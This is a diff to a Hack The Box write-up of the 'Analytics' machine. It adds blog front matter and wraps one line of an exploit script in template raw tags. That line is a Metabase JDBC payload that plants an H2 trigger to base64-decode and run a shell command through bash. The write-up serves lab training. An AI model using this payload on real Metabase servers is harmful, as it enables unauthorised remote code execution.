@@ -1,3 +1,12 @@
+---
+title: "Analytics"
+platform: htb
+date: 2023-10-20
+tags: ["RCE", "Docker", "Kernel Exploit"]
+os: "Linux"
+level: "Easy"
+---
+
 # Box: Analytics
 # Level: Easy
 # OS: Linux
@@ -161,7 +170,7 @@ payload = {
     "token": args.token,
     "details": {
         "details": {
-            "db": "zip:/app/metabase.jar!/sample-database.db;TRACE_LEVEL_SYSTEM_OUT=0\\;CREATE TRIGGER {random_string} BEFORE SELECT ON INFORMATION_SCHEMA.TABLES AS $$//javascript\njava.lang.Runtime.getRuntime().exec('bash -c {{echo,{command}}}|{{base64,-d}}|{{bash,-i}}')\n$$--=x".format(random_string = ''.join(random.choice(ascii_uppercase) for i in range(12)), command=command),
+{% raw %}            "db": "zip:/app/metabase.jar!/sample-database.db;TRACE_LEVEL_SYSTEM_OUT=0\\;CREATE TRIGGER {random_string} BEFORE SELECT ON INFORMATION_SCHEMA.TABLES AS $$//javascript\njava.lang.Runtime.getRuntime().exec('bash -c {{echo,{command}}}|{{base64,-d}}|{{bash,-i}}')\n$$--=x".format(random_string = ''.join(random.choice(ascii_uppercase) for i in range(12)), command=command),{% endraw %}
             "advanced-options": False,
             "ssl": True
         },
